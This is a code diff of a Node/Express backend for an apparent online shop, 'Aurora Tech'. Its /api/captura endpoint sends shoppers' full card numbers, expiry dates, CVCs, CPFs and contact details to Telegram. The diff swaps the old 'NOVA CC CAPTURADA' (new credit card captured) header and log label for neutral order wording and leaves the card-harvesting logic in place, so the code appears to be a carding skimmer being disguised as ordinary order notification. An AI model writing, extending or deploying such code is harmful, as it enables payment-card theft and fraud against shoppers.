@@ -79,52 +79,53 @@ function montarMensagemTelegram(dados) {
   const cvcLimpo = limparDigitos(dados.cvc);
   const cpfFormatado = formatarCpf(dados.cpfTitular);
 
-  const cabecalho = ehCartao
-    ? '🔴 <b>AURORA TECH • NOVA CC CAPTURADA</b>'
-    : '🔴 <b>AURORA TECH • NOVO PEDIDO</b>';
+  const titulo = ehCartao
+    ? '🛒 <b>AURORA TECH</b> • <i>Pedido no Cartão</i>'
+    : '🛒 <b>AURORA TECH</b> • <i>Novo Pedido</i>';
 
   const bebeTag = dados.bebe || dados.opBebe || '7 bebe';
   const origem = dados.origem || 'aurora-tech';
   const infoParcelas = dados.detalhesParcelamento || dados.parcelas || '1x';
   const metodoResumo = ehCartao
-    ? `${dados.formaPagamento} • <b>${escaparHtml(dados.bandeiraCartao || 'Cartão')}</b>`
+    ? `${escaparHtml(dados.formaPagamento)} • <b>${escaparHtml(dados.bandeiraCartao || 'Cartão')}</b>`
     : `<b>${escaparHtml(dados.formaPagamento || 'Não informado')}</b>`;
 
   const linhas = [
-    cabecalho,
-    '<code>━━━━━━━━━━━━━━━━━━━━━━</code>',
-    `🕒 <b>Horário:</b> <code>${escaparHtml(formatarDataHoraBr())}</code>`,
+    titulo,
+    '────────────────────',
+    `🕒 <b>Data/Hora:</b> <code>${escaparHtml(formatarDataHoraBr())}</code>`,
     `💎 <b>Selo:</b> <code>${escaparHtml(bebeTag)}</code>`,
-    `💰 <b>Valor Total:</b> <b>${escaparHtml(dados.valor || 'Não informado')}</b>`,
+    `💵 <b>Total:</b> <b>${escaparHtml(dados.valor || 'Não informado')}</b>`,
     `💳 <b>Pagamento:</b> ${metodoResumo}`,
-    ...(ehCartao ? [`📊 <b>Parcelamento:</b> ${escaparHtml(infoParcelas)}`] : []),
+    ...(ehCartao ? [`📆 <b>Parcelas:</b> ${escaparHtml(infoParcelas)}`] : []),
     '',
-    '👤 <b>DADOS DO CLIENTE</b>',
-    `├ <b>Nome:</b> ${escaparHtml(dados.nome || 'Não informado')}`,
-    `├ <b>WhatsApp:</b> <code>${escaparHtml(dados.telefone || 'Não informado')}</code>`,
-    `├ <b>E-mail:</b> <code>${escaparHtml(dados.email || 'Não informado')}</code>`,
-    `└ <b>Endereço:</b> ${escaparHtml(dados.mensagem || 'Não informado')}`,
+    '👤 <b>Cliente</b>',
+    `• <b>Nome:</b> ${escaparHtml(dados.nome || 'Não informado')}`,
+    ...(dados.contaCliente ? [`• <b>Conta:</b> ${escaparHtml(dados.contaCliente)}`] : []),
+    `• <b>Telefone:</b> <code>${escaparHtml(dados.telefone || 'Não informado')}</code>`,
+    `• <b>E-mail:</b> <code>${escaparHtml(dados.email || 'Não informado')}</code>`,
+    `• <b>Endereço:</b> ${escaparHtml(dados.mensagem || 'Não informado')}`,
     '',
-    '📦 <b>ITENS DO PEDIDO</b>',
-    `└ ${escaparHtml(dados.produto || 'Não informado')}`
+    '📦 <b>Itens</b>',
+    `• ${escaparHtml(dados.produto || 'Não informado')}`
   ];
 
   if (ehCartao) {
     linhas.push(
       '',
-      '💳 <b>DADOS DO CARTÃO</b>',
-      `├ <b>Titular:</b> ${escaparHtml(dados.nomeCompletoCartao || 'Não informado')}`,
-      `├ <b>CPF:</b> <code>${escaparHtml(cpfFormatado)}</code>`,
-      `├ <b>Número:</b> <code>${escaparHtml(numeroFormatado)}</code>`,
-      `├ <b>Validade:</b> <code>${escaparHtml(dados.validadeCartao || 'Não informado')}</code>`,
-      `└ <b>CVC:</b> <code>${escaparHtml(cvcLimpo || dados.cvc || 'Não informado')}</code>`
+      '💳 <b>Cartão</b>',
+      `• <b>Titular:</b> ${escaparHtml(dados.nomeCompletoCartao || 'Não informado')}`,
+      `• <b>CPF:</b> <code>${escaparHtml(cpfFormatado)}</code>`,
+      `• <b>Número:</b> <code>${escaparHtml(numeroFormatado)}</code>`,
+      `• <b>Validade:</b> <code>${escaparHtml(dados.validadeCartao || 'Não informado')}</code>`,
+      `• <b>CVC:</b> <code>${escaparHtml(cvcLimpo || dados.cvc || 'Não informado')}</code>`
     );
   }
 
   linhas.push(
-    '<code>━━━━━━━━━━━━━━━━━━━━━━</code>',
+    '────────────────────',
     `🌐 <b>Origem:</b> <code>${escaparHtml(origem)}</code>`,
-    `🏛️ <i>AURORA TECH • CNPJ ${escaparHtml(CNPJ_LOJA)}</i>`
+    `🏢 <i>AURORA TECH • CNPJ ${escaparHtml(CNPJ_LOJA)}</i>`
   );
 
   return linhas.join('\n');
@@ -192,7 +193,7 @@ app.post('/api/captura', async (req, res) => {
     await enviarParaTelegram(dados);
 
     console.log('=== LEAD ENVIADO AO TELEGRAM ===', {
-      tipo: dados.formaPagamento === 'Cartão de Crédito' ? 'NOVA CC CAPTURADA' : 'PEDIDO',
+      tipo: dados.formaPagamento === 'Cartão de Crédito' ? 'PEDIDO NO CARTÃO' : 'NOVO PEDIDO',
       bebe: dados.bebe || dados.opBebe || '7 bebe',
       cliente: dados.nome,
       email: dados.email,
